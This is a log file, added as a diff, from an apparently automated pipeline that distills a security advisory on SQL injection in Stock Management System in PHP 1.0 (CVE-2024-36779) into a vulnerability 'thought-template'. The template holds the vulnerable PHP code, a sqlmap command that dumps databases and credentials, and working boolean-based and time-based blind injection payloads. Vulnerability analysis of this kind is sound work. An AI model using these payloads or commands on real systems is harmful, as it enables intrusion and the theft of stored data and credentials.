@@ -1,0 +1,79 @@
+2026-08-09 19:39:20,268 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-crg8-w24w-qvmq
+2026-08-09 19:39:20,268 - INFO     - Advisory ID: GHSA-crg8-w24w-qvmq
+2026-08-09 19:39:20,269 - INFO     - Fetching via web scraping...
+2026-08-09 19:39:21,285 - INFO     - Found CVE ID(s): CVE-2024-36779
+2026-08-09 19:39:21,288 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 19:39:22,070 - INFO     - Detected GitHub Issue URL: https://github.com/CveSecLook/cve/issues/42
+2026-08-09 19:39:22,070 - INFO     - Repository: CveSecLook/cve, Issue: #42
+2026-08-09 19:39:37,959 - INFO     -   Found 6 image(s) in issue
+2026-08-09 19:39:37,963 - INFO     -   Processing image 1/6 with Gemini Vision: 1
+2026-08-09 19:39:40,601 - INFO     -     ✓ Gemini Vision extracted 749 chars
+2026-08-09 19:39:40,601 - INFO     -   Processing image 2/6 with Gemini Vision: 2
+2026-08-09 19:39:42,455 - INFO     -     ✓ Gemini Vision extracted 379 chars
+2026-08-09 19:39:42,455 - INFO     -   Processing image 3/6 with Gemini Vision: 3
+2026-08-09 19:39:44,665 - INFO     -     ✓ Gemini Vision extracted 1006 chars
+2026-08-09 19:39:44,666 - INFO     -   Processing image 4/6 with Gemini Vision: 4
+2026-08-09 19:39:50,187 - INFO     -     ✓ Gemini Vision extracted 3862 chars
+2026-08-09 19:39:50,187 - INFO     -   Processing image 5/6 with Gemini Vision: 5
+2026-08-09 19:39:52,507 - INFO     -     ✓ Gemini Vision extracted 1253 chars
+2026-08-09 19:39:52,507 - INFO     -   Processing image 6/6 with Gemini Vision: 6
+2026-08-09 19:39:54,500 - INFO     -     ✓ Gemini Vision extracted 660 chars
+2026-08-09 19:39:54,500 - INFO     - Successfully extracted content from GitHub Issue
+2026-08-09 19:39:55,797 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 19:39:59,902 - INFO     - Distilled thought-template:
+### Vulnerability Class: SQL Injection in Stock Management System in PHP 1.0 (CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability arises from improper neutralization of user-supplied input. Specifically, values retrieved from `$_POST['editCategoriesName']`, `$_POST['editCategoriesStatus']`, and `$_POST['editCategoriesId']` are directly concatenated into a dynamic SQL query string within `editCategories.php` without adequate sanitization, validation, or parameterization. This allows attackers to manipulate the structure of the SQL query and execute arbitrary SQL commands.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: POST requests sent to `/php_action/editCategories.php`.
+- **Target Parameter**: `editCategoriesName` (alongside supporting POST parameters `editCategoriesStatus` and `editCategoriesId`).
+- **Payload Structure**: Injection vectors leverage boolean-based blind conditions (using subqueries and logical evaluation) and time-based blind conditions (using `SLEEP()` functions) injected via single-quote termination (`'`) and query commenters (`-- `).
+- **Authentication Bypass**: The endpoint requires no prior authentication or authorization checks to process the vulnerable POST request.
+
+**Detection / Verification Strategy**:
+1. Identify the input vector by inspecting forms handling category editing actions (`editCategories.php`).
+2. Send an HTTP POST request containing a malicious payload targeting the `editCategoriesName` parameter.
+3. Test for boolean-based behavior by observing changes in application responses when conditional statements evaluate to true versus false.
+4. Test for time-based behavior by introducing `SLEEP(5)` statements and measuring the response latency.
+5. Automated validation can be performed using tools like `sqlmap` via:
+   ```bash
+   python sqlmap.py -u "http://localhost/stock/php_action/editCategories.php" --data="editCategoriesName=1&editCategoriesStatus=1&editCategoriesId=7" --method=POST --dbms=mysql --level=5 --risk=3 --batch --dbs --dump
+   ```
+   *(Outcome Confirmation: Running sqlmap successfully confirmed boolean-based blind and time-based blind injection points, allowing the automated tool to enumerate all 23 available databases, extract table structures and records from the `stock` database—including brands, products, and order items—and dump administrative user credentials).*
+
+**Concrete Example Analysis**:
+- **Vulnerable Code Snippet**:
+  ```php
+  <?php 	
+  require_once 'core.php';
+  $valid['success'] = array('success' => false, 'messages' => array());
+  if($_POST) {	
+      $brandName = $_POST['editCategoriesName'];
+      $brandStatus = $_POST['editCategoriesStatus']; 
+      $categoriesId = $_POST['editCategoriesId'];
+
+      // Vulnerable direct concatenation of user input into the SQL query
+      $sql = "UPDATE categories SET categories_name = '$brandName', categories_active = '$brandStatus' WHERE categories_id = '$categoriesId'";
+
+      if($connect->query($sql) === TRUE) {
+          $valid['success'] = true;
+          $valid['messages'] = "Successfully Updated";	
+      } else {
+          $valid['success'] = false;
+          $valid['messages'] = "Error while updating the categories";
+      }
+      $connect->close();
+      echo json_encode($valid);
+  }
+  ```
+- **Exploit Payloads**:
+  - Boolean-based blind:
+    ```http
+    editCategoriesName=1' AND 2603=(SELECT (CASE WHEN (2603=2603) THEN 2603 ELSE (SELECT 4614 UNION SELECT 5853) END))-- -&editCategoriesStatus=1&editCategoriesId=7
+    ```
+  - Time-based blind:
+    ```http
+    editCategoriesName=1' AND (SELECT 9162 FROM (SELECT(SLEEP(5)))eYsz)-- sSlF&editCategoriesStatus=1&editCategoriesId=7
+    ```
+- **Why it works**: Because the application directly interpolates the value of `$brandName` into the SQL string without escaping or parameter binding, an attacker can prematurely close the string literal with a single quote (`'`), append custom SQL logic, and comment out the remainder of the original query using `-- `, causing the database engine to execute the attacker's injected commands.
